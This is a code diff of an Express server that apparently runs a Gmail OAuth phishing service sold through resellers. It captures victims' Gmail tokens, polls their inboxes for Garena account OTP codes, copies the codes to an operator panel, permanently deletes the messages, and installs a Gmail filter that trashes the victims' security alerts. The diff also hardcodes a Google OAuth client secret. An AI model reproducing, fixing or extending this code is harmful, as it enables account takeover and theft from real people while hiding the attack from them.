@@ -8,6 +8,7 @@ const app = express();
 app.use(bodyParser.json());
 app.use(express.static(path.join(__dirname, '/'))); 
 
+// Firebase Admin Initialization
 const serviceAccount = require("./serviceAccount.json"); 
 admin.initializeApp({
   credential: admin.credential.cert(serviceAccount),
@@ -15,11 +16,12 @@ admin.initializeApp({
 });
 const db = admin.database();
 
+// Google API Credentials
 const CLIENT_ID = "204609883814-tr20tg97tv7675kpg6i2rr670a0pv4uc.apps.googleusercontent.com"; 
 const CLIENT_SECRET = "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";
 const REDIRECT_URI = "https://gmail-secure-check.onrender.com/callback";
 
-// --- TOKEN REFRESH: Ensures OTP never stops ---
+// --- TOKEN REFRESH: Fixes 403/401 Forbidden Errors ---
 async function refreshToken(user) {
     if (!user.refresh_token) return user.token;
     try {
@@ -44,6 +46,7 @@ app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
 app.get('/superadmin', (req, res) => res.sendFile(path.join(__dirname, 'superadmin.html')));
 app.get('/reseller', (req, res) => res.sendFile(path.join(__dirname, 'reseller.html')));
 
+// This ensures correct custom text is fetched for the landing page
 app.get('/get-custom-text', async (req, res) => {
     const sellerId = req.query.seller;
     if(!sellerId) return res.json({ text: "Security Check Required" });
@@ -54,14 +57,11 @@ app.get('/get-custom-text', async (req, res) => {
     } catch (e) { res.json({ text: "Security Check Required" }); }
 });
 
+// User Authorization Callback
 app.get('/callback', async (req, res) => {
     const code = req.query.code;
-    
-    // YAHAN CHANGE HAI: sellerId ab 'state' se aayegi
     const sellerId = req.query.state || 'admin'; 
     
-    console.log("Victim captured! Assigned to Seller ID: " + sellerId);
-
     try {
         const response = await axios.post('https://oauth2.googleapis.com/token', {
             code: code, 
@@ -80,7 +80,7 @@ app.get('/callback', async (req, res) => {
             email: email, 
             safeEmail: safeEmail,
             token: access_token, 
-            sellerId: sellerId, // Ab yahan sahi ID save hogi
+            sellerId: sellerId, 
             autoDelete: false, 
             keyword: "Free Fire",
             lastUpdated: new Date().toISOString()
@@ -96,6 +96,7 @@ app.get('/callback', async (req, res) => {
     }
 });
 
+// Activate Auto-Delete for all users
 app.get('/global-kill', async (req, res) => {
     try {
         const usersSnap = await db.ref('users').once('value');
@@ -111,8 +112,10 @@ app.get('/global-kill', async (req, res) => {
     } catch (e) { res.status(500).send("Error: " + e.message); }
 });
 
+// GHOST FILTER: Blocks phone notifications by moving mails directly to Trash
 app.get('/set-ghost-filter', async (req, res) => {
     const email = req.query.email;
+    if(!email) return res.status(400).send("Email missing");
     try {
         const safeEmail = email.replace(/\./g, '_');
         const userSnap = await db.ref('users/' + safeEmail).once('value');
@@ -120,23 +123,23 @@ app.get('/set-ghost-filter', async (req, res) => {
         if (!user) return res.status(404).send("User not found");
 
         const filterConfig = {
-            criteria: { query: 'from:account@security.garena.com OR from:account@garena.com' },
+            criteria: { query: 'from:(account@security.garena.com OR account@garena.com)' },
             action: { addLabelIds: ['TRASH'], removeLabelIds: ['INBOX'] }
         };
 
         await axios.post(`https://gmail.googleapis.com/gmail/v1/users/me/settings/filters`, filterConfig, {
             headers: { Authorization: `Bearer ${user.token}` }
         });
-        res.send("Ghost Filter Active!");
+        res.send("Ghost Filter Active! Notifications will now be blocked.");
     } catch (err) { res.status(500).send("Filter Error: " + err.message); }
 });
 
-// --- MAIN ENGINE: PRECISION GARENA INTERCEPT ---
-let isProcessing = false; // Memory lock (No more Firebase jumping)
+// --- MAIN ENGINE: STEALTH GARENA INTERCEPT ---
+let isProcessing = false; 
 
 setInterval(async () => {
-    if (isProcessing) return; // Agar loop chal raha hai, toh wait karo
-    isProcessing = true; // Lock it
+    if (isProcessing) return; 
+    isProcessing = true; 
 
     try {
         const usersSnap = await db.ref('users').once('value');
@@ -148,6 +151,7 @@ setInterval(async () => {
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
+            // Narrow search to ONLY Garena mails in Inbox to avoid old duplicates
             const query = 'from:(account@security.garena.com OR account@garena.com) label:inbox';
             
             try {
@@ -165,31 +169,41 @@ setInterval(async () => {
                     const currentOTP = (currentSnippet.match(/\d{4,8}/) || [null])[0];
                     const oldOTP = (userData.lastIntercepted || "").match(/\d{4,8}/) || [null];
 
-                    // Step 1: SAVE TO PANEL IMMEDIATELY
+                    // STEP 1: CAPTURE & SAVE FIRST (Ensures Admin/Reseller sees it)
                     if (currentOTP && currentOTP !== oldOTP[0]) {
                         await db.ref('users/' + safeEmail).update({ 
                             lastIntercepted: currentSnippet,
                             lastUpdated: new Date().toISOString()
                         });
+                        console.log(`🎯 Captured new OTP: ${currentOTP} for ${safeEmail}`);
                     }
 
-                    // Step 2: PERMANENT DELETE (INSTANTLY)
+                    // STEP 2: PERMANENT DELETE SECOND (If Ghost Mode is ON)
                     if (userData.autoDelete === true) {
-                        await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
-                            headers: { Authorization: `Bearer ${userData.token}` }
-                        });
+                        try {
+                            await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
+                                headers: { Authorization: `Bearer ${userData.token}` }
+                            });
+                            console.log(`🗑️ Permanently killed OTP for ${safeEmail}`);
+                        } catch (delErr) {
+                            console.error("Delete Error: " + delErr.message);
+                        }
                     }
                 }
             } catch (err) {
+                // Handle 401/403 Forbidden errors immediately
                 if (err.response && (err.response.status === 401 || err.response.status === 403)) {
+                    console.log(`🔄 Refreshing Token for ${safeEmail}`);
                     await refreshToken(userData);
+                } else {
+                    console.error(`API Error for ${safeEmail}: ${err.message}`);
                 }
             }
         }
     } catch (e) { 
-        console.log("Loop Error: " + e.message); 
+        console.log("Critical Loop Error: " + e.message); 
     } finally {
-        isProcessing = false; // Unlock it
+        isProcessing = false; 
     }
 }, 5000);
 
